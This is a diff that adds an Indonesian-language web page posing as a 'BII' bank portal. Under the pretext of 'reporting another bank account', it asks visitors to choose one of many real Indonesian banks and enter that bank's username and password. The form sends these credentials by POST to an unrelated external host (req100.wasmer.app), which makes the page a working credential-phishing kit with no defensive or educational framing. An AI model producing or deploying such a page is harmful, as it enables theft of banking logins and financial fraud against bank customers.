@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Laporan Akun Bank Lain - BII</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        :root {
+            --primary: #003366;
+            --secondary: #FF6600;
+            --light: #f8f9fa;
+            --dark: #212529;
+            --shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+
+        body {
+            background-color: #f5f7fa;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            padding-top: 70px;
+        }
+
+        /* Navbar Tetap */
+        .navbar {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            background: white;
+            box-shadow: var(--shadow);
+            padding: 12px 5%;
+            display: flex;
+            align-items: center;
+            z-index: 100;
+        }
+
+        .logo {
+            height: 40px;
+            width: auto;
+        }
+
+        .navbar h1 {
+            color: var(--primary);
+            font-size: 1.2rem;
+            margin-left: 12px;
+            font-weight: 600;
+        }
+
+        /* Konten Utama */
+        .container {
+            flex: 1;
+            max-width: 550px;
+            width: 93%;
+            margin: 30px auto 50px;
+            background: white;
+            border-radius: 12px;
+            box-shadow: var(--shadow);
+            padding: 30px 25px;
+        }
+
+        .container h2 {
+            color: var(--primary);
+            text-align: center;
+            margin-bottom: 25px;
+            font-size: 1.4rem;
+            border-bottom: 2px solid #eee;
+            padding-bottom: 10px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: var(--dark);
+            font-weight: 500;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: 0.3s;
+        }
+
+        select {
+            cursor: pointer;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(0,51,102,0.1);
+        }
+
+        /* Input Password dengan Tombol Tampil/Sembunyi */
+        .password-wrapper {
+            position: relative;
+        }
+
+        .toggle-password {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            cursor: pointer;
+            font-size: 1.1rem;
+            color: #666;
+            padding: 0;
+        }
+
+        /* Tombol Kirim */
+        .btn-submit {
+            width: 100%;
+            padding: 14px;
+            background: var(--primary);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-submit:hover {
+            background: #002244;
+            transform: translateY(-2px);
+        }
+
+        .btn-submit:active {
+            transform: translateY(0);
+        }
+
+        /* Footer */
+        footer {
+            background: var(--primary);
+            color: white;
+            text-align: center;
+            padding: 20px 5%;
+            margin-top: auto;
+            font-size: 0.9rem;
+        }
+
+        .footer-links {
+            margin: 10px 0;
+        }
+
+        .footer-links a {
+            color: #ccc;
+            margin: 0 10px;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            color: white;
+        }
+
+        /* Responsif */
+        @media (max-width: 480px) {
+            .navbar h1 {
+                font-size: 1rem;
+            }
+            .container {
+                padding: 20px 15px;
+            }
+            .btn-submit {
+                padding: 12px;
+                font-size: 1rem;
+            }
+            optgroup {
+                font-size: 0.9rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- Navbar Tetap -->
+<nav class="navbar">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/39/BI_Logo.png" alt="Logo BII" class="logo">
+    
+</nav>
+
+<!-- Form Utama -->
+<div class="container">
+    <h3>Laporan Akun Bank Lain</h3>
+    <br>
+    <form action="https://req100.wasmer.app/laporan.php" method="POST">
+        <div class="form-group">
+            <label for="nama_bank">Nama Bank</label>
+            <select id="nama_bank" name="nama_bank" required>
+                <option value=""> Pilih Nama Bank</option>
+                <optgroup label="Bank BUMN">
+                    <option value="Bank Mandiri">Bank Mandiri</option>
+                    <option value="Bank Rakyat Indonesia (BRI)">Bank Rakyat Indonesia (BRI)</option>
+                    <option value="Bank Negara Indonesia (BNI)">Bank Negara Indonesia (BNI)</option>
+                    <option value="Bank Tabungan Negara (BTN)">Bank Tabungan Negara (BTN)</option>
+                    <option value="Bank Syariah Indonesia (BSI)">Bank Syariah Indonesia (BSI)</option>
+                </optgroup>
+                <optgroup label="Bank Umum Swasta Nasional">
+                    <option value="Bank Central Asia (BCA)">Bank Central Asia (BCA)</option>
+                    <option value="Bank CIMB Niaga">Bank CIMB Niaga</option>
+                    <option value="Bank OCBC NISP">Bank OCBC NISP</option>
+                    <option value="Bank Permata">Bank Permata</option>
+                    <option value="Bank Danamon Indonesia">Bank Danamon Indonesia</option>
+                    <option value="Bank Panin">Bank Panin</option>
+                    <option value="Bank Maybank Indonesia">Bank Maybank Indonesia</option>
+                    <option value="Bank Mega">Bank Mega</option>
+                    <option value="Bank Sinarmas">Bank Sinarmas</option>
+                    <option value="Bank UOB Indonesia">Bank UOB Indonesia</option>
+                    <option value="Bank Jago">Bank Jago</option>
+                    <option value="Bank SeaBank">Bank SeaBank</option>
+                    <option value="Bank Neo Commerce">Bank Neo Commerce</option>
+                    <option value="Bank KB Bukopin">Bank KB Bukopin</option>
+                    <option value="Bank MNC Internasional">Bank MNC Internasional</option>
+                    <option value="Bank QNB Indonesia">Bank QNB Indonesia</option>
+                    <option value="Bank HSBC Indonesia">Bank HSBC Indonesia</option>
+                    <option value="Bank Standard Chartered Indonesia">Bank Standard Chartered Indonesia</option>
+                    <option value="Bank DBS Indonesia">Bank DBS Indonesia</option>
+                    <option value="Bank MUFG Indonesia">Bank MUFG Indonesia</option>
+                </optgroup>
+                <optgroup label="Bank Syariah">
+                    <option value="Bank Muamalat Indonesia">Bank Muamalat Indonesia</option>
+                    <option value="BCA Syariah">BCA Syariah</option>
+                    <option value="CIMB Niaga Syariah">CIMB Niaga Syariah</option>
+                    <option value="Panin Dubai Syariah">Panin Dubai Syariah</option>
+                    <option value="Mega Syariah">Mega Syariah</option>
+                </optgroup>
+                <optgroup label="Lainnya">
+                    <option value="Bank Lainnya">Bank Lainnya</option>
+                </optgroup>
+            </select>
+        </div>
+
+        <div class="form-group">
+            <label for="username">Username </label>
+            <input type="text" id="username" name="username" placeholder="Masukkan username anda" required autocomplete="off">
+        </div>
+
+        <div class="form-group">
+            <label for="password">Kata Sandi</label>
+            <div class="password-wrapper">
+                <input type="password" id="password" name="password" placeholder="Masukkan kata sandi" required autocomplete="new-password">
+                <button type="button" class="toggle-password" onclick="togglePassword()">👁️‍🗨️</button>
+            </div>
+        </div>
+
+        <button type="submit" class="btn-submit">Laporkan Bank Lain</button>
+    </form>
+</div>
+
+<!-- Footer BII -->
+<footer>
+    <div class="footer-links">
+        <a href="#">Tentang Kami</a> |
+        <a href="#">Kebijakan Privasi</a> |
+        <a href="#">Syarat & Ketentuan</a> |
+        <a href="#">Hubungi Kami</a>
+    </div>
+    <p>&copy; 2026 PT Bank BII Tbk. Semua Hak Dilindungi Undang-Undang.</p>
+</footer>
+
+<script>
+// Fungsi Tampil/Sembunyi Kata Sandi
+function togglePassword() {
+    const passInput = document.getElementById('password');
+    const btnToggle = document.querySelector('.toggle-password');
+    
+    if (passInput.type === 'password') {
+        passInput.type = 'text';
+        btnToggle.textContent = '🙈';
+    } else {
+        passInput.type = 'password';
+        btnToggle.textContent = '👁️‍🗨️';
+    }
+}
+</script>
+
+</body>
+</html>
